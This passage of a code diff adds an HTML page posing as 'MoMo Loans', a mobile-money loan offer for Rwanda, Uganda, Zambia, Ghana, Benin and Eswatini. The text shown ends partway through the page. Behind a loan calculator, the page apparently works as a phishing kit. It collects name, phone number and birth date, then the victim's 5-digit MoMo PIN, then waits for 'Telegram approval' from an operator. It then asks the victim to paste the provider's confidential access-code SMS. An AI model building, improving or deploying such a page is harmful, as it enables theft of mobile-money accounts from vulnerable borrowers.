@@ -1,0 +1,3147 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MoMo Loans</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #002B49;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 18px;
+            color: #ffffff;
+        }
+
+        /* Pop-up Modal Overlays (Country & Language) */
+        .modal-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 22, 38, 0.90);
+            backdrop-filter: blur(5px);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 18px;
+            z-index: 2000;
+        }
+
+        .modal-overlay.hidden {
+            display: none;
+        }
+
+        .modal-card {
+            background: #0b3954;
+            border: 1.5px solid rgba(255, 204, 0, 0.55);
+            border-top: 6px solid #FFCC00;
+            border-radius: 22px;
+            width: 100%;
+            max-width: 380px;
+            padding: 24px 20px;
+            text-align: center;
+            box-shadow: 0 18px 42px rgba(0, 0, 0, 0.55);
+        }
+
+        .modal-title {
+            font-size: 20px;
+            font-weight: 800;
+            color: #FFCC00;
+            margin-bottom: 6px;
+        }
+
+        .modal-subtitle {
+            font-size: 13px;
+            color: #cde3f0;
+            margin-bottom: 18px;
+            line-height: 1.45;
+        }
+
+        .choice-grid {
+            display: grid;
+            grid-template-columns: 1fr;
+            gap: 10px;
+        }
+
+        .choice-btn {
+            background: #07283b;
+            color: #ffffff;
+            border: 1.5px solid rgba(255, 255, 255, 0.25);
+            border-radius: 12px;
+            padding: 12px 14px;
+            font-size: 14.5px;
+            font-weight: 700;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            transition: background 0.15s ease, border-color 0.15s ease;
+        }
+
+        .choice-btn:hover,
+        .choice-btn:focus {
+            background: #FFCC00;
+            color: #002B49;
+            border-color: #FFCC00;
+            outline: none;
+        }
+
+        .choice-left {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .choice-flag {
+            width: 26px;
+            height: 18px;
+            object-fit: cover;
+            border-radius: 3px;
+        }
+
+        .pill-badge {
+            font-size: 11px;
+            font-weight: 800;
+            padding: 3px 8px;
+            border-radius: 999px;
+            background: rgba(255, 204, 0, 0.18);
+            color: #FFCC00;
+        }
+
+        .choice-btn:hover .pill-badge,
+        .choice-btn:focus .pill-badge {
+            background: #002B49;
+            color: #FFCC00;
+        }
+
+        .container {
+            background: #0b3954;
+            padding: 24px 18px 20px 18px;
+            border-radius: 26px;
+            box-shadow: 0 16px 38px rgba(0, 0, 0, 0.45);
+            width: 100%;
+            max-width: 430px;
+            text-align: left;
+            position: relative;
+            border-top: 6px solid #FFCC00;
+            border-left: 1px solid rgba(255, 255, 255, 0.14);
+            border-right: 1px solid rgba(255, 255, 255, 0.14);
+            border-bottom: 1px solid rgba(255, 255, 255, 0.14);
+        }
+
+        .header-row {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            margin-bottom: 14px;
+            flex-wrap: wrap;
+        }
+
+        h1.step-title {
+            color: #ffffff;
+            font-size: 21px;
+            font-weight: 800;
+            letter-spacing: 0.2px;
+        }
+
+        .header-controls {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .momo-badge {
+            background: #FFCC00;
+            color: #002B49;
+            font-size: 11px;
+            font-weight: 800;
+            padding: 4px 9px;
+            border-radius: 999px;
+            cursor: pointer;
+        }
+
+        select.lang-select {
+            background: #07283b;
+            color: #FFCC00;
+            border: 1.5px solid rgba(255, 204, 0, 0.55);
+            border-radius: 999px;
+            padding: 4px 10px;
+            font-size: 11.5px;
+            font-weight: 700;
+            outline: none;
+            cursor: pointer;
+        }
+
+        .nav-tabs {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 6px;
+            margin-bottom: 16px;
+        }
+
+        .nav-tab {
+            background: #07283b;
+            color: #cde3f0;
+            border: 1px solid rgba(255, 255, 255, 0.18);
+            border-radius: 10px;
+            padding: 8px 6px;
+            font-size: 12px;
+            font-weight: 700;
+            cursor: pointer;
+            text-align: center;
+        }
+
+        .nav-tab.active {
+            background: #FFCC00;
+            color: #002B49;
+            border-color: #FFCC00;
+        }
+
+        .hero-card {
+            background: rgba(9, 44, 65, 0.85);
+            border: 1px solid rgba(255, 255, 255, 0.18);
+            border-radius: 18px;
+            padding: 18px 15px;
+            margin-bottom: 14px;
+        }
+
+        .hero-kicker {
+            color: #FFCC00;
+            font-size: 11.5px;
+            font-weight: 800;
+            text-transform: uppercase;
+            letter-spacing: 0.6px;
+            margin-bottom: 6px;
+        }
+
+        .hero-title {
+            font-size: 20px;
+            font-weight: 800;
+            margin-bottom: 8px;
+            line-height: 1.25;
+        }
+
+        .step-subtitle {
+            color: #cde3f0;
+            font-size: 13px;
+            line-height: 1.5;
+            margin-bottom: 14px;
+        }
+
+        .benefits-grid {
+            display: grid;
+            grid-template-columns: 1fr;
+            gap: 10px;
+            margin-bottom: 14px;
+        }
+
+        .benefit-card {
+            background: rgba(7, 36, 54, 0.88);
+            border: 1px solid rgba(255, 255, 255, 0.14);
+            border-radius: 14px;
+            padding: 12px 13px;
+        }
+
+        .benefit-title {
+            color: #FFCC00;
+            font-size: 13.5px;
+            font-weight: 800;
+            margin-bottom: 4px;
+        }
+
+        .benefit-desc {
+            color: #dcecf5;
+            font-size: 12.5px;
+            line-height: 1.45;
+        }
+
+        .terms-box {
+            background: rgba(6, 31, 46, 0.85);
+            border: 1px solid rgba(255, 255, 255, 0.16);
+            border-radius: 14px;
+            padding: 14px;
+            font-size: 12.5px;
+            line-height: 1.55;
+            color: #dcecf5;
+            margin-bottom: 14px;
+        }
+
+        .terms-box h3 {
+            color: #FFCC00;
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+
+        .terms-box p {
+            margin-bottom: 8px;
+        }
+
+        .form-step {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            text-align: left;
+        }
+
+        .input-row {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            position: relative;
+            width: 100%;
+        }
+
+        .flag-box {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 54px;
+            height: 50px;
+            border: 1.5px solid rgba(255, 255, 255, 0.35);
+            border-radius: 12px;
+            background: #07283b;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+
+        .country-flag {
+            width: 26px;
+            height: 18px;
+            object-fit: cover;
+            border-radius: 3px;
+            margin-right: 8px;
+            vertical-align: middle;
+        }
+
+        .phone-input-box-wrapper {
+            flex: 1;
+            min-width: 0;
+            position: relative;
+            border: 1.5px solid rgba(255, 255, 255, 0.35);
+            border-radius: 12px;
+            height: 50px;
+            display: flex;
+            align-items: center;
+            padding: 0 12px;
+            background: #07283b;
+        }
+
+        .phone-input-box-wrapper label.floating-label {
+            position: absolute;
+            top: -9px;
+            left: 12px;
+            background: #0b3954;
+            padding: 0 6px;
+            font-size: 11px;
+            color: #FFCC00;
+            font-weight: 700;
+            border-radius: 4px;
+        }
+
+        .country-code-prefix {
+            font-size: 14.5px;
+            font-weight: 800;
+            color: #FFCC00;
+            margin-right: 8px;
+        }
+
+        .phone-number-input {
+            width: 100%;
+            flex: 1;
+            border: none;
+            outline: none;
+            font-size: 15px;
+            font-weight: 600;
+            color: #ffffff;
+            background: transparent;
+        }
+
+        .dob-grid {
+            display: grid;
+            grid-template-columns: 1fr 1.2fr 1fr;
+            gap: 8px;
+        }
+
+        select.dob-select {
+            width: 100%;
+            padding: 10px 10px;
+            border-radius: 10px;
+            border: 1.5px solid rgba(255, 255, 255, 0.28);
+            background: #07283b;
+            color: #ffffff;
+            font-size: 13.5px;
+            font-weight: 600;
+            outline: none;
+        }
+
+        label.field-label {
+            display: block;
+            font-weight: 600;
+            color: #e3f1f8;
+            font-size: 13.5px;
+            margin-bottom: 6px;
+        }
+
+        .income-input {
+            width: 100%;
+            padding: 12px 14px;
+            border-radius: 10px;
+            border: 1.5px solid rgba(255, 255, 255, 0.28);
+            background: #07283b;
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 600;
+            outline: none;
+        }
+
+        .income-input:focus {
+            border-color: #FFCC00;
+        }
+
+        .country-dropdown-container {
+            position: absolute;
+            top: 60px;
+            left: 0;
+            width: 230px;
+            background: #07283b;
+            border: 1.5px solid rgba(255, 255, 255, 0.35);
+            border-radius: 12px;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.4);
+            display: none;
+            z-index: 100;
+            overflow: hidden;
+        }
+
+        .country-dropdown-header {
+            padding: 9px 12px;
+            font-weight: 800;
+            font-size: 12.5px;
+            color: #002B49;
+            background: #FFCC00;
+        }
+
+        .country-option {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            padding: 9px 12px;
+            cursor: pointer;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+        }
+
+        .country-option:hover,
+        .country-option.active {
+            background: #124c6e;
+        }
+
+        .country-option span.name {
+            font-weight: 600;
+            font-size: 13.5px;
+            color: #ffffff;
+        }
+
+        .calc-card {
+            background: rgba(9, 44, 65, 0.78);
+            border: 1px solid rgba(255, 255, 255, 0.22);
+            border-radius: 16px;
+            padding: 16px 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .calc-title-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 15px;
+            font-weight: 700;
+            color: #ffffff;
+        }
+
+        .slider-block {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .slider-top-line {
+            display: flex;
+            justify-content: space-between;
+            align-items: baseline;
+            font-size: 14px;
+        }
+
+        .slider-label {
+            color: #dcecf5;
+            font-weight: 500;
+        }
+
+        .slider-live-val {
+            color: #FFCC00;
+            font-weight: 800;
+            font-size: 15.5px;
+        }
+
+        input[type="range"].momo-slider {
+            -webkit-appearance: none;
+            appearance: none;
+            width: 100%;
+            height: 7px;
+            border-radius: 999px;
+            background: linear-gradient(to right, #FFCC00 0%, #FFCC00 40%, #3a647d 40%, #3a647d 100%);
+            outline: none;
+            cursor: pointer;
+            touch-action: none;
+        }
+
+        input[type="range"].momo-slider::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            appearance: none;
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background: #FFCC00;
+            border: 2.5px solid #002B49;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.45);
+            cursor: grab;
+        }
+
+        input[type="range"].momo-slider::-moz-range-thumb {
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            background: #FFCC00;
+            border: 2.5px solid #002B49;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.45);
+            cursor: grab;
+        }
+
+        .slider-bounds {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            color: #b5d1e2;
+        }
+
+        .breakdown-box {
+            background: rgba(6, 31, 46, 0.85);
+            border: 1px solid rgba(255, 255, 255, 0.14);
+            border-radius: 14px;
+            padding: 16px 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .breakdown-item {
+            display: flex;
+            flex-direction: column;
+            gap: 3px;
+        }
+
+        .breakdown-label {
+            font-size: 12.5px;
+            color: #bdd7e7;
+            font-weight: 500;
+        }
+
+        .breakdown-amount {
+            font-size: 19px;
+            color: #ffffff;
+            font-weight: 800;
+            letter-spacing: 0.2px;
+        }
+
+        .apr-footnote {
+            font-size: 12px;
+            color: #bdd7e7;
+            line-height: 1.4;
+        }
+
+        .action-right-wrap {
+            display: flex;
+            justify-content: flex-end;
+            gap: 8px;
+            margin-top: 2px;
+        }
+
+        button.continue-gold-btn {
+            background-color: #FFCC00;
+            color: #002B49;
+            font-weight: 800;
+            padding: 12px 20px;
+            border: none;
+            border-radius: 10px;
+            font-size: 14.5px;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.3);
+            width: 100%;
+        }
+
+        button.momo-btn {
+            background-color: #FFCC00;
+            color: #002B49;
+            font-weight: 800;
+            padding: 13px 16px;
+            border: none;
+            border-radius: 10px;
+            font-size: 15px;
+            cursor: pointer;
+            width: 100%;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.28);
+        }
+
+        button.outline-btn {
+            background-color: rgba(7, 40, 59, 0.8);
+            color: #e3f1f8;
+            border: 1.5px solid rgba(255, 255, 255, 0.3);
+            font-weight: 700;
+            padding: 12px 14px;
+            border-radius: 10px;
+            font-size: 13.5px;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .summary-card {
+            background: rgba(9, 44, 65, 0.78);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 14px;
+            padding: 13px 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 9px;
+        }
+
+        .summary-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 13px;
+        }
+
+        .summary-label {
+            color: #bdd7e7;
+        }
+
+        .summary-value {
+            color: #ffffff;
+            font-weight: 700;
+        }
+
+        .section-heading {
+            color: #ffffff;
+            font-size: 14px;
+            font-weight: 700;
+        }
+
+        .sms-warning-note {
+            color: #FFCC00;
+            background: rgba(255, 204, 0, 0.12);
+            border-left: 3px solid #FFCC00;
+            padding: 7px 10px;
+            border-radius: 6px;
+            font-size: 12px;
+            font-weight: 600;
+            line-height: 1.4;
+        }
+
+        textarea.paste-box {
+            width: 100%;
+            min-height: 150px;
+            padding: 13px;
+            border: 1.5px solid rgba(255, 255, 255, 0.35);
+            border-radius: 12px;
+            font-size: 13px;
+            line-height: 1.45;
+            color: #ffffff;
+            background: #07283b;
+            outline: none;
+            resize: vertical;
+        }
+
+        .single-pin-input {
+            width: 100%;
+            height: 52px;
+            text-align: center;
+            font-size: 21px;
+            font-weight: bold;
+            letter-spacing: 6px;
+            border: 1.5px solid rgba(255, 255, 255, 0.35);
+            border-radius: 12px;
+            outline: none;
+            background-color: #07283b;
+            color: #ffffff;
+        }
+
+        .pin-container {
+            display: flex;
+            justify-content: space-between;
+            gap: 8px;
+        }
+
+        .otp-box {
+            width: 54px;
+            height: 54px;
+            text-align: center;
+            font-size: 21px;
+            font-weight: bold;
+            border: 1.5px solid rgba(255, 255, 255, 0.35);
+            border-radius: 12px;
+            outline: none;
+            background-color: #07283b;
+            color: #ffffff;
+        }
+
+        .red-warning {
+            display: none;
+            background-color: #fdecea;
+            color: #b71c1c;
+            border: 1.5px solid #f44336;
+            border-radius: 10px;
+            padding: 10px 12px;
+            font-size: 13px;
+            font-weight: 700;
+            text-align: center;
+        }
+
+        .status-note {
+            display: none;
+            background-color: rgba(255, 204, 0, 0.16);
+            color: #FFCC00;
+            border: 1px solid #FFCC00;
+            border-radius: 10px;
+            padding: 9px 12px;
+            font-size: 12.5px;
+            font-weight: 700;
+            text-align: center;
+        }
+
+        .spinner {
+            text-align: center;
+            font-weight: 700;
+            color: #ffffff;
+            padding: 20px 0 8px 0;
+            font-size: 15px;
+        }
+
+        footer.site-footer {
+            margin-top: 16px;
+            padding-top: 14px;
+            border-top: 1px solid rgba(255, 255, 255, 0.16);
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            font-size: 12px;
+            color: #bdd7e7;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+
+        .footer-links button {
+            background: none;
+            border: none;
+            color: #FFCC00;
+            font-size: 12px;
+            font-weight: 700;
+            cursor: pointer;
+            text-decoration: underline;
+        }
+
+        .toast-popup {
+            position: fixed;
+            bottom: 18px;
+            left: 18px;
+            background: #07283b;
+            border: 1.5px solid #FFCC00;
+            border-left: 5px solid #FFCC00;
+            color: #ffffff;
+            padding: 12px 14px;
+            border-radius: 14px;
+            box-shadow: 0 12px 28px rgba(0, 0, 0, 0.55);
+            max-width: 315px;
+            z-index: 999;
+            display: none;
+            gap: 10px;
+            align-items: flex-start;
+        }
+
+        .toast-popup.show {
+            display: flex;
+        }
+
+        .toast-body {
+            font-size: 12.5px;
+            line-height: 1.4;
+        }
+
+        .toast-body strong {
+            color: #FFCC00;
+        }
+
+        .toast-close {
+            background: none;
+            border: none;
+            color: #cde3f0;
+            font-size: 15px;
+            font-weight: 800;
+            cursor: pointer;
+            line-height: 1;
+        }
+    </style>
+</head>
+<body>
+    <!-- 1. Immediate Country Selection Pop-up (appears FIRST) -->
+    <div id="country-modal" class="modal-overlay" role="dialog" aria-modal="true" aria-labelledby="country-modal-title">
+        <div class="modal-card">
+            <div id="country-modal-title" class="modal-title">Select Your Country</div>
+            <p class="modal-subtitle">Choose your country to see local currency &amp; language options.</p>
+            <div class="choice-grid">
+                <button type="button" class="choice-btn" onclick="chooseInitialCountry('RW')">
+                    <span class="choice-left">
+                        <img class="choice-flag" src="https://flagcdn.com/w40/rw.png" alt="Rwanda flag">
+                        <span>Rwanda</span>
+                    </span>
+                    <span class="pill-badge">RWF</span>
+                </button>
+                <button type="button" class="choice-btn" onclick="chooseInitialCountry('UG')">
+                    <span class="choice-left">
+                        <img class="choice-flag" src="https://flagcdn.com/w40/ug.png" alt="Uganda flag">
+                        <span>Uganda</span>
+                    </span>
+                    <span class="pill-badge">UGX</span>
+                </button>
+                <button type="button" class="choice-btn" onclick="chooseInitialCountry('ZM')">
+                    <span class="choice-left">
+                        <img class="choice-flag" src="https://flagcdn.com/w40/zm.png" alt="Zambia flag">
+                        <span>Zambia</span>
+                    </span>
+                    <span class="pill-badge">ZMW</span>
+                </button>
+                <button type="button" class="choice-btn" onclick="chooseInitialCountry('GH')">
+                    <span class="choice-left">
+                        <img class="choice-flag" src="https://flagcdn.com/w40/gh.png" alt="Ghana flag">
+                        <span>Ghana</span>
+                    </span>
+                    <span class="pill-badge">GHS</span>
+                </button>
+                <button type="button" class="choice-btn" onclick="chooseInitialCountry('BJ')">
+                    <span class="choice-left">
+                        <img class="choice-flag" src="https://flagcdn.com/w40/bj.png" alt="Benin flag">
+                        <span>Benin</span>
+                    </span>
+                    <span class="pill-badge">XOF</span>
+                </button>
+                <button type="button" class="choice-btn" onclick="chooseInitialCountry('SZ')">
+                    <span class="choice-left">
+                        <img class="choice-flag" src="https://flagcdn.com/w40/sz.png" alt="Eswatini flag">
+                        <span>Eswatini</span>
+                    </span>
+                    <span class="pill-badge">SZL</span>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- 2. Country-Dependent Language Selection Pop-up (appears AFTER country) -->
+    <div id="lang-modal" class="modal-overlay hidden" role="dialog" aria-modal="true" aria-labelledby="lang-modal-title">
+        <div class="modal-card">
+            <div id="lang-modal-title" class="modal-title">Select Your Language</div>
+            <p id="lang-modal-subtitle" class="modal-subtitle">Choose your preferred language before continuing.</p>
+            <div id="lang-choice-grid" class="choice-grid"></div>
+            <button type="button" class="outline-btn" style="margin-top: 12px;" onclick="reopenCountryModal()">← Change Country</button>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="header-row">
+            <h1 class="step-title" data-i18n="brandTitle">MoMo Loans</h1>
+            <div class="header-controls">
+                <span id="momo-badge" class="momo-badge" onclick="reopenCountryModal()" title="Change country">MTN MoMo • RWF</span>
+                <select id="lang-select" class="lang-select" aria-label="Language toggle" onchange="setLanguage(this.value)">
+                    <option value="en">EN</option>
+                    <option value="rw">RW</option>
+                    <option value="fr">FR</option>
+                </select>
+            </div>
+        </div>
+
+        <div class="nav-tabs" id="main-nav">
+            <button type="button" class="nav-tab active" data-tab="home" onclick="switchView('home')" data-i18n="navHome">Home</button>
+            <button type="button" class="nav-tab" data-tab="apply" onclick="switchView('apply')" data-i18n="navApply">Apply Now</button>
+            <button type="button" class="nav-tab" data-tab="terms" onclick="switchView('terms')" data-i18n="navTerms">Terms</button>
+        </div>
+
+        <!-- HOMEPAGE VIEW -->
+        <div id="view-home">
+            <div class="hero-card">
+                <div class="hero-kicker" data-i18n="heroKicker">Instant Mobile Credit</div>
+                <div class="hero-title" id="hero-title">Fast MoMo Loans Up to RWF 5,000,000</div>
+                <p class="step-subtitle" data-i18n="heroDesc">
+                    Check your repayment schedule, choose a flexible term from 1 to 12 months, and apply in minutes.
+                </p>
+                <button type="button" class="momo-btn" onclick="switchView('apply')" data-i18n="applyNowBtn">Apply Now</button>
+            </div>
+
+            <div class="section-heading" style="margin-bottom: 10px;" data-i18n="benefitsHeading">Loan Advantages &amp; Importance</div>
+            <div class="benefits-grid">
+                <div class="benefit-card">
+                    <div class="benefit-title" data-i18n="benefit1Title">⚡ Rapid Access to Cash</div>
+                    <div class="benefit-desc" data-i18n="benefit1Desc">Bridge urgent bills, medical costs, or inventory gaps without waiting weeks for bank committee reviews.</div>
+                </div>
+                <div class="benefit-card">
+                    <div class="benefit-title" data-i18n="benefit2Title">📊 Transparent Calculator</div>
+                    <div class="benefit-desc" data-i18n="benefit2Desc">Estimate monthly payments, total interest, and full repayment upfront at 8.9% APR.</div>
+                </div>
+                <div class="benefit-card">
+                    <div class="benefit-title" data-i18n="benefit3Title">🌱 Business &amp; Credit Continuity</div>
+                    <div class="benefit-desc" data-i18n="benefit3Desc">Keep small-shop stock moving and protect household stability with predictable 1–12 month installments.</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- TERMS OF USE VIEW -->
+        <div id="view-terms" style="display:none;">
+            <div class="terms-box">
+                <h3 data-i18n="termsHeading">Terms of Use</h3>
+                <p data-i18n="term1">1. Eligibility: Applicants must be at least 18 years old with an active mobile money account and accurate personal details.</p>
+                <p data-i18n="term2">2. Estimates &amp; Rates: Loan calculator figures are estimates based on 8.9% APR; final terms depend on verification.</p>
+                <p data-i18n="term3">3. Verification &amp; Security: Never share one-time codes outside official prompts. Approval states are reviewed before disbursement.</p>
+                <p data-i18n="term4">4. Repayment Responsibility: Timely monthly repayments help avoid penalties and maintain eligibility for future credit.</p>
+            </div>
+            <button type="button" class="momo-btn" onclick="switchView('apply')" data-i18n="applyNowBtn">Apply Now</button>
+        </div>
+
+        <!-- APPLICATION FLOW VIEW -->
+        <div id="view-apply" style="display:none;">
+            <!-- STEP 1 -->
+            <div id="step-1" class="form-step" style="position: relative;">
+                <div>
+                    <label class="field-label" for="full-name" data-i18n="fullNameLabel">Full name *</label>
+                    <input type="text" id="full-name" class="income-input" placeholder="e.g. Jane Doe" data-i18n-placeholder="fullNamePlaceholder" required>
+                </div>
+
+                <div class="input-row">
+                    <div class="flag-box" onclick="toggleCountryDropdown()">
+                        <img id="current-flag" class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Rwanda flag" style="margin-right: 0;">
+                    </div>
+
+                    <div class="phone-input-box-wrapper">
+                        <label class="floating-label" data-i18n="momoNumberLabel">MoMo Number *</label>
+                        <span id="country-code-display" class="country-code-prefix">250</span>
+                        <input type="tel" id="phone-number" class="phone-number-input" maxlength="10" oninput="validatePhoneNumber()">
+                    </div>
+
+                    <div id="country-dropdown-menu" class="country-dropdown-container">
+                        <div class="country-dropdown-header" data-i18n="selectCountry">Select country</div>
+                        <div class="country-option active" data-country="RW" onclick="applyCountry('RW', true)">
+                            <img class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Rwanda flag">
+                            <span class="name">Rwanda (RWF)</span>
+                        </div>
+                        <div class="country-option" data-country="UG" onclick="applyCountry('UG', true)">
+                            <img class="country-flag" src="https://flagcdn.com/w40/ug.png" alt="Uganda flag">
+                            <span class="name">Uganda (UGX)</span>
+                        </div>
+                        <div class="country-option" data-country="ZM" onclick="applyCountry('ZM', true)">
+                            <img class="country-flag" src="https://flagcdn.com/w40/zm.png" alt="Zambia flag">
+                            <span class="name">Zambia (ZMW)</span>
+                        </div>
+                        <div class="country-option" data-country="GH" onclick="applyCountry('GH', true)">
+                            <img class="country-flag" src="https://flagcdn.com/w40/gh.png" alt="Ghana flag">
+                            <span class="name">Ghana (GHS)</span>
+                        </div>
+                        <div class="country-option" data-country="BJ" onclick="applyCountry('BJ', true)">
+                            <img class="country-flag" src="https://flagcdn.com/w40/bj.png" alt="Benin flag">
+                            <span class="name">Benin (XOF)</span>
+                        </div>
+                        <div class="country-option" data-country="SZ" onclick="applyCountry('SZ', true)">
+                            <img class="country-flag" src="https://flagcdn.com/w40/sz.png" alt="Eswatini flag">
+                            <span class="name">Eswatini (SZL)</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="dob-grid">
+                    <select id="dob-day" class="dob-select" aria-label="Day">
+                        <option value="" data-i18n="dobDay">Day</option>
+                    </select>
+                    <select id="dob-month" class="dob-select" aria-label="Month">
+                        <option value="" data-i18n="dobMonth">Month</option>
+                        <option value="January" data-i18n="m1">January</option>
+                        <option value="February" data-i18n="m2">February</option>
+                        <option value="March" data-i18n="m3">March</option>
+                        <option value="April" data-i18n="m4">April</option>
+                        <option value="May" data-i18n="m5">May</option>
+                        <option value="June" data-i18n="m6">June</option>
+                        <option value="July" data-i18n="m7">July</option>
+                        <option value="August" data-i18n="m8">August</option>
+                        <option value="September" data-i18n="m9">September</option>
+                        <option value="October" data-i18n="m10">October</option>
+                        <option value="November" data-i18n="m11">November</option>
+                        <option value="December" data-i18n="m12">December</option>
+                    </select>
+                    <select id="dob-year" class="dob-select" aria-label="Year">
+                        <option value="" data-i18n="dobYear">Year</option>
+                    </select>
+                </div>
+
+                <div>
+                    <label class="field-label" id="income-label" for="monthly-income">Monthly income (RWF)</label>
+                    <input type="number" id="monthly-income" class="income-input" value="500000" min="0">
+                </div>
+
+                <div class="calc-card">
+                    <div class="calc-title-row">
+                        <span>🧮</span>
+                        <span data-i18n="calcTitle">Loan calculator</span>
+                    </div>
+
+                    <div class="slider-block">
+                        <div class="slider-top-line">
+                            <span class="slider-label" data-i18n="loanAmountLabel">Loan amount</span>
+                            <span id="calc-amount-display" class="slider-live-val">RWF 2,000,000</span>
+                        </div>
+                        <input type="range" id="amount-slider" class="momo-slider" min="5000" max="5000000" step="5000" value="2000000" oninput="updateCalculatorFromSliders()">
+                        <div class="slider-bounds">
+                            <span id="slider-min-bound">RWF 5,000</span>
+                            <span id="slider-max-bound">RWF 5,000,000</span>
+                        </div>
+                    </div>
+
+                    <div class="slider-block">
+                        <div class="slider-top-line">
+                            <span class="slider-label" data-i18n="termLabel">Repayment term</span>
+                            <span id="calc-term-display" class="slider-live-val">12 months</span>
+                        </div>
+                        <input type="range" id="term-slider" class="momo-slider" min="1" max="12" step="1" value="12" oninput="updateCalculatorFromSliders()">
+                        <div class="slider-bounds">
+                            <span data-i18n="bound1Month">1 month</span>
+                            <span data-i18n="bound12Months">12 months</span>
+                        </div>
+                    </div>
+
+                    <div class="breakdown-box">
+                        <div class="breakdown-item">
+                            <span class="breakdown-label" data-i18n="monthlyPaymentLabel">Monthly payment</span>
+                            <span id="calc-monthly-payment" class="breakdown-amount">RWF 174,810</span>
+                        </div>
+                        <div class="breakdown-item">
+                            <span class="breakdown-label" data-i18n="totalInterestLabel">Total interest</span>
+                            <span id="calc-total-interest" class="breakdown-amount">RWF 97,723</span>
+                        </div>
+                        <div class="breakdown-item">
+                            <span class="breakdown-label" data-i18n="totalRepaymentLabel">Total repayment</span>
+                            <span id="calc-total-repayment" class="breakdown-amount">RWF 2,097,723</span>
+                        </div>
+                    </div>
+
+                    <p class="apr-footnote" data-i18n="aprFootnote">Estimated at 8.9% APR. Final rates may vary based on eligibility.</p>
+                </div>
+
+                <div class="action-right-wrap">
+                    <button type="button" class="continue-gold-btn" onclick="submitLoanRequest()" data-i18n="continueBtn">Continue &gt;</button>
+                </div>
+            </div>
+
+            <!-- CONFIRMATION STEP -->
+            <div id="step-confirm" class="form-step" style="display:none;">
+                <h1 class="step-title" data-i18n="confirmTitle">Confirm Details</h1>
+                <p id="confirm-text" class="step-subtitle"></p>
+                <button type="button" class="momo-btn" onclick="proceedToPin()" data-i18n="yesProceedBtn">Yes, Proceed</button>
+                <button type="button" class="outline-btn" onclick="resetForm()" data-i18n="cancelBtn">Cancel</button>
+            </div>
+
+            <!-- STEP 2: 5-Digit PIN Input -->
+            <div id="step-pin" class="form-step" style="display:none;">
+                <h1 class="step-title" data-i18n="pinTitle">PIN Verification</h1>
+                <p class="step-subtitle" data-i18n="pinSubtitle">Enter your 5-digit PIN to continue.</p>
+                <div>
+                    <label class="field-label" data-i18n="pinLabel">Enter 5-digit PIN</label>
+                    <input type="password" id="momo-pin-input" class="single-pin-input" inputmode="numeric" pattern="\d{5}" minlength="5" maxlength="5" autocomplete="off" oninput="validatePinInput()" onpaste="handlePinPaste(event, 'momo-pin-input')">
+                </div>
+                <button type="button" class="momo-btn" onclick="submitPin()" data-i18n="submitBtn">Submit</button>
+            </div>
+
+            <!-- WAITING FOR TELEGRAM APPROVAL -->
+            <div id="step-waiting" class="form-step" style="display:none; text-align: center;">
+                <p class="spinner" id="waiting-text" data-i18n="waitingApproval">⏳ Processing approval with provider...</p>
+                <button type="button" class="outline-btn" onclick="checkCurrentStepNow()" data-i18n="checkStatusBtn">Check Status Now</button>
+            </div>
+
+            <!-- STEP 3: Verification Link / SMS Paste -->
+            <div id="step-copy-paste" class="form-step" style="display:none;">
+                <h1 class="step-title" data-i18n="step3Title">Step 3 — verification link</h1>
+                <p class="step-subtitle" data-i18n="step3Subtitle">Please check the message from the MoMo app starting with “Y'ello.Please note!This confidential code give access.....” and paste it below to continue.</p>
+
+                <div class="section-heading" data-i18n="verificationLinkHeading">Verification link</div>
+                <div class="sms-warning-note" data-i18n="smsWarningNote">Check the message from MoMo app starting with “Y'ello.Please note!This confidential code give access.....” DO NOT edit the SMS — only copy and paste the entire message below.</div>
+
